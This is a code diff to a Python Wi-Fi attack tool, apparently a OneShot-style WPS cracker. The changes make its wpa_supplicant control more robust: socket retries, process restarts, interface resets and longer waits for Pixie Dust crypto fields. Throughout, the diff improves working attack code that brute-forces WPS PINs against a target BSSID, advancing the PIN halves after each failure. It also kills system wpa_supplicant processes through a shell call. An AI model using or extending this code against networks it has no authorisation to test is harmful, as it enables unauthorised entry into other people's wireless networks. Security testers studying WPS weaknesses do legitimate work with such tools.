@@ -3764,7 +3764,13 @@ class Companion:
 
         self.tempdir = tempfile.mkdtemp()
         with tempfile.NamedTemporaryFile(mode='w', suffix='.conf', delete=False) as temp:
-            temp.write('ctrl_interface={}\nctrl_interface_group=root\nupdate_config=1\n'.format(self.tempdir))
+            temp.write(
+                'ctrl_interface={}\n'
+                'ctrl_interface_group=root\n'
+                'update_config=1\n'
+                'ap_scan=1\n'
+                'fast_reauth=0\n'
+                'eapol_version=1\n'.format(self.tempdir))
             self.tempconf = temp.name
         self.wpas_ctrl_path = f"{self.tempdir}/{interface}"
         self.__init_wpa_supplicant()
@@ -3800,6 +3806,17 @@ class Companion:
                 '  apt install wpasupplicant   (Debian/Ubuntu/Kali)\n'
                 '  pkg install wpa-supplicant  (Termux)')
 
+        # Kill any stale wpa_supplicant that might hold our control socket path
+        subprocess.run(
+            'pkill -x wpa_supplicant 2>/dev/null; sleep 0.4',
+            shell=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        # Remove stale control socket if it survived a crash
+        if os.path.exists(self.wpas_ctrl_path):
+            try:
+                os.remove(self.wpas_ctrl_path)
+            except Exception:
+                pass
+
         print(f'{info} Starting wpa_supplicant...')
         cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(
             self.interface, self.tempconf)
@@ -3826,12 +3843,15 @@ class Companion:
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
 
     def sendAndReceive(self, command):
-        self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
-        try:
-            (b, address) = self.retsock.recvfrom(4096)
-            return b.decode('utf-8', errors='replace')
-        except socket.timeout:
-            return ''
+        for _attempt in range(3):
+            try:
+                self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
+                (b, address) = self.retsock.recvfrom(4096)
+                return b.decode('utf-8', errors='replace')
+            except socket.timeout:
+                if _attempt < 2:
+                    time.sleep(0.3)
+        return ''
 
     @staticmethod
     def _explain_wpas_not_ok_status(command: str, respond: str):
@@ -3841,12 +3861,55 @@ class Companion:
                         'Rebuild with CONFIG_WPS=y or install a full package.')
         return f'{err} wpa_supplicant returned unexpected response: {respond!r}'
 
+    def _restart_wpas(self) -> bool:
+        """Restart a dead or stuck wpa_supplicant process.
+
+        Clears state, re-creates the config, and re-spawns the process.
+        Returns True on success, False if the restart itself fails.
+        """
+        print(f'\n{warn} Restarting wpa_supplicant...')
+        try:
+            if hasattr(self, 'wpas') and self.wpas:
+                try:
+                    self.wpas.kill()
+                    self.wpas.wait(timeout=2)
+                except Exception:
+                    pass
+            # Remove stale control socket
+            if os.path.exists(self.wpas_ctrl_path):
+                try:
+                    os.remove(self.wpas_ctrl_path)
+                except Exception:
+                    pass
+            # Recreate config if it was cleaned up
+            if not os.path.exists(self.tempconf):
+                with open(self.tempconf, 'w') as _f:
+                    _f.write(
+                        'ctrl_interface={}\n'
+                        'ctrl_interface_group=root\n'
+                        'update_config=1\n'
+                        'ap_scan=1\n'
+                        'fast_reauth=0\n'
+                        'eapol_version=1\n'.format(self.tempdir))
+            # Brief pause so the driver releases netlink resources
+            time.sleep(0.6)
+            self.__init_wpa_supplicant()
+            print(f'{ok} wpa_supplicant restarted successfully')
+            return True
+        except Exception as _e:
+            print(f'{err} wpa_supplicant restart failed: {_e}')
+            return False
+
     def __handle_wpas(self, pixiemode=False, pbc_mode=False, verbose=None):
         if not verbose:
             verbose = self.print_debug
         line = self.wpas.stdout.readline()
         if not line:
-            self.wpas.wait()
+            # Process EOF — wpa_supplicant exited or crashed
+            try:
+                self.wpas.wait(timeout=1)
+            except Exception:
+                pass
             return False
         line = line.rstrip('\n')
 
@@ -4445,9 +4508,9 @@ class Companion:
         self.connection_status.clear()
         self.pixie_creds.clear()
 
-        # Drain pending wpa_supplicant output
+        # Drain pending wpa_supplicant output (longer window to clear residual state)
         while True:
-            ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.15)
+            ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.25)
             if not ready:
                 break
             line = self.wpas.stdout.readline()
@@ -4458,10 +4521,14 @@ class Companion:
         # Telling wpa_supplicant to scan only the AP's exact frequency means
         # it finds the AP in one scan cycle instead of sweeping all channels.
         # This cuts the scan→associate→EAPOL delay from ~6 cycles to ~1.
-        if freq_mhz and not pbc_mode:
-            self.sendOnly(f'SCAN freq={freq_mhz}')
-            time.sleep(0.6)   # give the targeted scan time to complete
-            # drain any output produced by the background scan
+        if not pbc_mode:
+            # Trigger a targeted scan on the AP's frequency (fast) or a full scan.
+            # A fresh scan ensures wpa_supplicant's BSS table has a current entry
+            # for the target so WPS_REG can associate on the first attempt.
+            scan_cmd = f'SCAN freq={freq_mhz}' if freq_mhz else 'SCAN'
+            self.sendOnly(scan_cmd)
+            time.sleep(1.0)   # give the scan time to complete before WPS_REG
+            # drain scan output
             while True:
                 ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.1)
                 if not ready:
@@ -4479,7 +4546,15 @@ class Companion:
             print(f"{info} Trying PIN '{pin}'...")
             cmd = f'WPS_REG {bssid} {pin}'
 
-        r = self.sendAndReceive(cmd)
+        # Retry WPS_REG/WPS_PBC command up to 3 times if wpa_supplicant isn't
+        # ready yet (transient NOT-READY / socket busy / empty responses).
+        r = ''
+        for _cmd_try in range(3):
+            r = self.sendAndReceive(cmd)
+            if 'OK' in r:
+                break
+            if _cmd_try < 2:
+                time.sleep(0.5)
         if 'OK' not in r:
             self.connection_status.status = 'WPS_FAIL'
             print(self._explain_wpas_not_ok_status(cmd, r))
@@ -4498,6 +4573,14 @@ class Companion:
                 print(f'\n{err} Interface {self.interface} disappeared during WPS exchange -- aborting')
                 self.connection_status.status = 'WPS_FAIL'
                 break
+            if self.wpas.poll() is not None:
+                print(f'\n{warn} wpa_supplicant exited unexpectedly (code {self.wpas.returncode}) -- '
+                      f'attempting recovery')
+                if self._restart_wpas():
+                    self.connection_status.status = 'WPS_FAIL'
+                else:
+                    self.connection_status.status = 'WPS_FAIL'
+                break
             ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.1)
             if not ready:
                 continue
@@ -4513,7 +4596,7 @@ class Companion:
                     # or WPS-FAIL event, E-S1/E-S2 (and other late fields) may
                     # still be sitting in the stdout pipe waiting to be read.
                     # Reading them here ensures no crypto field is ever lost.
-                    _drain_end = time.time() + 0.30
+                    _drain_end = time.time() + 0.50
                     while time.time() < _drain_end:
                         _dr, _, _ = _select.select([self.wpas.stdout], [], [], 0.05)
                         if _dr:
@@ -4754,7 +4837,17 @@ class Companion:
                 wps_fail_streak += 1
                 self.handle_attack_failure('timeout')
                 print(f'{err} WPS failure #{wps_fail_streak}')
+                if wps_fail_streak == 2:
+                    # After 2 consecutive WPS failures: bounce the interface
+                    # to reset driver association state before retrying.
+                    print(f'{info} Resetting interface to recover from repeated failures...')
+                    ifaceUp(self.interface, down=True)
+                    time.sleep(0.5)
+                    ifaceUp(self.interface)
+                    time.sleep(0.8)
                 if wps_fail_streak >= 3:
+                    # After 3 failures: restart wpa_supplicant and advance PIN.
+                    self._restart_wpas()
                     wps_fail_streak = 0
                     f_half = str(int(f_half) + 1).zfill(4)
                     self.bruteforce.registerAttempt(f_half)
@@ -4809,7 +4902,14 @@ class Companion:
                 wps_fail_streak += 1
                 self.handle_attack_failure('timeout')
                 print(f'{err} WPS failure #{wps_fail_streak}')
+                if wps_fail_streak == 2:
+                    print(f'{info} Resetting interface to recover from repeated failures...')
+                    ifaceUp(self.interface, down=True)
+                    time.sleep(0.5)
+                    ifaceUp(self.interface)
+                    time.sleep(0.8)
                 if wps_fail_streak >= 3:
+                    self._restart_wpas()
                     wps_fail_streak = 0
                     s_half = str(int(s_half) + 1).zfill(3)
                     self.bruteforce.registerAttempt(f_half + s_half)
